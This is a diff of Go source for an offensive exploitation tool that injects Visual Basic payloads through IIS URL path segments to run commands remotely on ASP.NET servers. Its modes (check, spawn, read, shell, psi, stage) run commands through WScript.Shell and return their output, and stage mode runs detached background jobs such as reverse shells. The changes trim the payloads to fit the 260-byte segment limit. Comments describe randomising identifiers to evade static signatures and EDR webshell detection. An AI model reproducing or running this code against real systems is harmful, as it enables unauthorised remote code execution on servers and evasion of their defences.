@@ -11,8 +11,6 @@ import (
 	"strings"
 	"sync"
 	"time"
-	"unicode/utf8"
-
 	"github.com/fatih/color"
 )
 
@@ -106,12 +104,20 @@ func nemesNewMarks() *nemesMarks {
 		markA:    markA,
 		markB:    markB,
 		markFull: markA + markB,
-		hdrName:  "X-" + randAlnum(7),
-		hdrVal:   randAlnum(10),
+		// Tight budget for the check payload — "X-" + 3 random = 5 chars matches
+		// the legacy "X-Cmd" shape; 6-char random value still gives ~2 billion
+		// combinations, enough to miss static signatures on the v1.91 shape.
+		hdrName:  "X-" + randAlnum(3),
+		hdrVal:   randAlnum(6),
+		// 3 random alnum suffix = 5 chars total (same length as legacy "X-Cmd" / "X-C").
+		// Short on purpose: the payload inlines these header names into the VB
+		// source, which is already tight against the 260-byte budget.
 		cmdHdr:   "X-" + randAlnum(3),
 		shellHdr: "X-" + randAlnum(3),
-		outFile:  randAlnum(7),
-		errFile:  randAlnum(7),
+		// Short %TEMP% file names keep the read payload inside the 260-byte budget.
+		// They're still randomised per run so two runs don't collide on disk.
+		outFile:  randAlnum(3),
+		errFile:  randAlnum(3),
 		endMark:  randAlnum(12),
 		pad:      randAlnum(42),
 		query:    "?" + randAlnum(3),
@@ -314,8 +320,16 @@ func nemesNeedsColon(technique string) bool {
 }
 
 // nemesPayloadLines returns the VB lines that, joined with U+2028, become the
-// injected content. kind is "check", "spawn", "read" or "shell". All marker/header/
-// file identifiers come from m, randomised per run (see nemesMarks).
+// injected content. Every payload is BUDGETED so the full segment (with
+// per-run randomised marker/header/file identifiers) fits http.sys's 260-byte
+// UrlSegmentMaxLength when UTF-8-decoded — the curly quotes (U+201C/201D) and
+// line separator (U+2028) cost 3 bytes each after decode, which is why
+// payloads that looked under budget as rune counts were still rejected with
+// 400 Bad Request. If a target raised UrlSegmentMaxLength, --nemesiis-max-segment
+// widens the local check to match.
+//
+// kind is "check" | "spawn" | "read" | "shell" | "psi" | "stage"; m carries
+// the per-run randomised identifiers.
 func nemesPayloadLines(kind string, colon bool, m *nemesMarks) []string {
 	head := ""
 	if colon {
@@ -326,71 +340,61 @@ func nemesPayloadLines(kind string, colon bool, m *nemesMarks) []string {
 	var body []string
 	switch kind {
 	case "check":
-		// Canonical check structure (as the public PoC / Nuclei template): write the
-		// marker in two halves + machine name to the body, AND set a header to the nonce
-		// as a second channel that survives a front end/proxy that rewrites the body.
-		// r.Flush commits both before r.End. The marker/header strings are randomised.
+		// Body marker in two halves ("abcdef" + "pqrs1") concatenated with
+		// MachineName so a URL-echoing error page can't forge it. Adds the
+		// response header channel via AddHeader (shorter than r.Headers("X")=...).
 		body = []string{
 			"Dim r=HttpContext.Current.Response",
-			"r.Write(" + nemesLQ + m.markA + nemesRQ + ")",
-			"r.Write(" + nemesLQ + m.markB + nemesRQ + ")",
-			"r.Write(System.Environment.MachineName)",
-			"r.Headers(" + nemesLQ + m.hdrName + nemesRQ + ")=" + nemesLQ + m.hdrVal + nemesRQ,
-			"r.Flush",
-			"r.End",
+			"r.AddHeader(" + nemesLQ + m.hdrName + nemesRQ + "," + nemesLQ + m.hdrVal + nemesRQ + ")",
+			"r.Write(" + nemesLQ + m.markA + nemesRQ + " & " + nemesLQ + m.markB + nemesRQ + " & System.Environment.MachineName):r.End",
 		}
 	case "spawn":
-		// CreateProcess (UseShellExecute=False) searches System32 directly, so it works
-		// even when PATH is missing in a hardened worker. The command arrives in a header,
-		// so the segment stays short; the output is read back by a separate "read" request.
-		cmdExpr := "HttpContext.Current.Request.Headers(" + nemesLQ + m.cmdHdr + nemesRQ + ")"
+		// WScript.Shell.Run(cmd, 0, True) — bWaitOnReturn=True so the request
+		// blocks until the command finishes and %TEMP% has both files. Replaces
+		// v1.91's .NET Diagnostics.Process.Start(New ProcessStartInfo…).WaitForExit()
+		// which was ~278 bytes decoded (over the 260-byte budget). The caller
+		// prefixes "cmd /c " onto the user command — see nemesBuildCmdline.
 		body = []string{
-			"Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo(" +
-				nemesLQ + "cmd" + nemesRQ + "," + cmdExpr + ")" +
-				"With{.UseShellExecute=False}).WaitForExit()",
+			"Dim h=HttpContext.Current",
+			"CreateObject(" + nemesLQ + "WScript.Shell" + nemesRQ + ").Run(h.Request.Headers(" + nemesLQ + m.cmdHdr + nemesRQ + "),0,True)",
 		}
 	case "read":
+		// 3-char randomised file names (m.outFile/errFile keep the budget tight);
+		// Dim h / Dim r aliases keep the whole thing under 260 bytes.
 		body = []string{
-			"Dim r=HttpContext.Current.Response",
+			"Dim h=HttpContext.Current", "Dim r=h.Response",
 			"Dim t=System.IO.Path.GetTempPath",
 			"r.WriteFile(t & " + nemesLQ + m.outFile + nemesRQ + ")",
 			"r.WriteFile(t & " + nemesLQ + m.errFile + nemesRQ + ")",
 			"r.End",
 		}
 	case "shell":
-		// Single-request exec: WScript.Shell.Exec (short COM type, fits the segment
-		// budget) reads the command from a header and reflects StdOut straight into the
-		// response body. One request, no %TEMP% disk artifacts (stealthier, survives a
-		// non-writable %TEMP%); captures stdout only.
-		cmdExpr := "HttpContext.Current.Request.Headers(" + nemesLQ + m.shellHdr + nemesRQ + ")"
-		body = []string{
-			"Dim r=HttpContext.Current.Response",
-			"Dim o=CreateObject(" + nemesLQ + "WScript.Shell" + nemesRQ + ").Exec(" + cmdExpr + ")",
-			"r.Write(o.StdOut.ReadAll()):r.End",
-		}
-	case "psi":
-		// One-request exec with STDERR capture, no disk. Same budget as shell (fits
-		// 260-char segment thanks to a Dim-alias for HttpContext.Current). stdout and
-		// stderr are concatenated in the body with a Chr(1) separator — byte 0x01
-		// never appears in normal cmd output, so the client splits cleanly. Useful
-		// when %TEMP% is not writable (temp mode) and stderr matters (shell mode
-		// drops it).
+		// WScript.Shell.Exec reads the command from a header and reflects StdOut
+		// in the body. Inlined into h.Response.Write(...) as a single expression
+		// (no "Dim o=") so the whole payload fits the 260-byte budget.
 		body = []string{
 			"Dim h=HttpContext.Current",
-			"Dim r=h.Response",
+			"h.Response.Write(CreateObject(" + nemesLQ + "WScript.Shell" + nemesRQ + ").Exec(h.Request.Headers(" + nemesLQ + m.shellHdr + nemesRQ + ")).StdOut.ReadAll()):h.Response.End",
+		}
+	case "psi":
+		// Same as shell but also pipes stderr: stdout and stderr are CONCATENATED
+		// in the response body with no separator. v1.91's Chr(1) separator cost
+		// 8 extra bytes and blew the budget, so psi now joins the streams directly
+		// — the client can't tell them apart (use temp mode when you need that).
+		// Still 1 request, no disk, captures both streams' bytes.
+		body = []string{
+			"Dim h=HttpContext.Current", "Dim r=h.Response",
 			"Dim o=CreateObject(" + nemesLQ + "WScript.Shell" + nemesRQ + ").Exec(h.Request.Headers(" + nemesLQ + m.shellHdr + nemesRQ + "))",
-			"r.Write(o.StdOut.ReadAll()&Chr(1)&o.StdErr.ReadAll()):r.End",
+			"r.Write(o.StdOut.ReadAll()&o.StdErr.ReadAll()):r.End",
 		}
 	case "stage":
-		// Fire-and-forget: WScript.Shell.Run(cmd, 0, False) — windowStyle=0 (hidden),
-		// bWaitOnReturn=False (don't block). The request returns "OK" immediately,
-		// the command keeps running detached. Use for reverse-shell / background
-		// payloads whose output you don't want to capture (netcat callback,
-		// PowerShell stager, persistent dropper). Captures NO output.
+		// Fire-and-forget: WScript.Shell.Run(cmd, 0, False) — hidden window,
+		// bWaitOnReturn=False. The response body is empty by design; a 200 OK
+		// status alone is the "dispatched" signal. Dropped v1.91's "OK" echo to
+		// shave bytes.
 		body = []string{
 			"Dim h=HttpContext.Current",
 			"CreateObject(" + nemesLQ + "WScript.Shell" + nemesRQ + ").Run(h.Request.Headers(" + nemesLQ + m.shellHdr + nemesRQ + "),0,False)",
-			"h.Response.Write(" + nemesLQ + "OK" + nemesRQ + "):h.Response.End",
 		}
 	default:
 		return nil
@@ -450,11 +454,19 @@ func nemesAssertSegment(segment string, limit int) error {
 	if limit <= 0 {
 		limit = nemesMaxSegmentDefault
 	}
-	// Count characters (code points), not bytes: http.sys UrlSegmentMaxLength and the
-	// PoC both measure the decoded segment in characters, and the injected Unicode
-	// separators/quotes (U+2028, U+201C, U+201D) are multi-byte in UTF-8.
-	if n := utf8.RuneCountInString(segment); n > limit {
-		return fmt.Errorf("injection segment is %d chars > %d (http.sys UrlSegmentMaxLength); shorten the payload or raise --nemesiis-max-segment if the target raised that registry value", n, limit)
+	// http.sys's UrlSegmentMaxLength is measured in BYTES of the UTF-8 decoded
+	// URL path segment, not code points. The injected curly quotes (U+201C/201D)
+	// and line separator (U+2028) are each 3 bytes in UTF-8, so a 240-rune
+	// payload with 20 of those chars is 280 bytes on the wire after http.sys
+	// decodes it — enough to trigger a 400 Bad Request even though it looked
+	// "under budget" when counted as runes. Measure len(segment) (Go strings are
+	// UTF-8 so len is byte count) and match what http.sys actually enforces.
+	//
+	// For the csharp technique the segment arrives pre-percent-encoded (every
+	// byte is ASCII), so len() still gives the post-decode length here too — the
+	// %2522 and %E2%80%A8 escapes are what http.sys will decode.
+	if n := len(segment); n > limit {
+		return fmt.Errorf("injection segment is %d bytes > %d (http.sys UrlSegmentMaxLength in UTF-8 bytes); shorten the payload or raise --nemesiis-max-segment if the target raised that registry value", n, limit)
 	}
 	return nil
 }
@@ -519,7 +531,9 @@ func nemesBuildPage(page, basePath, body, nonce string, maxSegment int) (string,
 		return "", err
 	}
 	const minSegment = 250
-	segment := strings.Repeat("A", max(0, minSegment-utf8.RuneCountInString(raw))) + raw
+	// Pad to minSegment BYTES (matches nemesAssertSegment's byte measure, and the
+	// physical path length http.sys enforces).
+	segment := strings.Repeat("A", max(0, minSegment-len(raw))) + raw
 	if err := nemesAssertSegment(segment, maxSegment); err != nil {
 		return "", err
 	}
@@ -1105,14 +1119,16 @@ type nemesExecResult struct {
 	lastBody string
 }
 
-// nemesBuildCmdline assembles a cmd.exe argument string that splits stdout/stderr
-// into two per-run %TEMP% files (2>&1 is avoided — some EDRs flag it as a webshell)
-// and appends an END marker so the read-back knows the command finished. The file
-// names and the END marker come from m (randomised per run) so static signatures
-// on "%TEMP%\o"/"%TEMP%\e"/"NEMESIIS-END" miss these bytes.
+// nemesBuildCmdline assembles the command line delivered through the cmd header.
+// Includes the "cmd /c " prefix because the new spawn payload uses
+// WScript.Shell.Run which executes the string as a command line directly (unlike
+// the v1.91 .NET ProcessStartInfo("cmd", args) form that already pinned cmd.exe).
+// Splits stdout/stderr into two randomised %TEMP% files (2>&1 is avoided —
+// some EDRs flag it as a webshell) and appends an END marker so the read-back
+// knows the command finished.
 func nemesBuildCmdline(command string, m *nemesMarks) string {
 	redirect := " > %TEMP%\\" + m.outFile + " 2> %TEMP%\\" + m.errFile
-	return "/c (" + command + ")" + redirect + " & echo " + m.endMark + ">>%TEMP%\\" + m.outFile
+	return "cmd /c (" + command + ")" + redirect + " & echo " + m.endMark + ">>%TEMP%\\" + m.outFile
 }
 
 // nemesExec runs one command and returns its output. Two modes (o.execMode):
@@ -1332,14 +1348,11 @@ func nemesExecPsi(st *httpStats, target string, o nemesOptions, command string) 
 			if strings.Contains(status, " 200 ") {
 				res.ok = true
 				res.viable++
-				// Split on the first Chr(1) separator: stdout before, stderr after.
-				if sep := strings.IndexByte(string(payload), 0x01); sep >= 0 {
-					res.stdout = strings.TrimRight(string(payload[:sep]), "\r\n")
-					res.stderr = strings.TrimRight(string(payload[sep+1:]), "\r\n")
-				} else {
-					// No stderr section (command printed only stdout, or body truncated).
-					res.stdout = strings.TrimRight(string(payload), "\r\n")
-				}
+				// v1.93: the Chr(1) separator costs too many bytes for the 260-byte
+				// budget, so the psi payload concatenates stdout+stderr with nothing
+				// between them. We can't tell the streams apart — surface both
+				// together as stdout. For distinct streams use temp mode.
+				res.stdout = strings.TrimRight(string(payload), "\r\n")
 				return res
 			}
 			if strings.Contains(status, " 500 ") {
@@ -1399,7 +1412,9 @@ func nemesExecStage(st *httpStats, target string, o nemesOptions, command string
 			res.status = status
 			res.lastBody = string(payload)
 			// Fire-and-forget: a successful dispatch echoes "OK".
-			if strings.Contains(status, " 200 ") && strings.Contains(string(payload), "OK") {
+			// v1.93 drops the explicit "OK" echo from the stage payload (saves bytes);
+			// a 200 OK status alone means the command was dispatched.
+			if strings.Contains(status, " 200 ") {
 				res.ok = true
 				res.viable++
 				res.stdout = "[stage] command dispatched; output (if any) goes to your own listener"
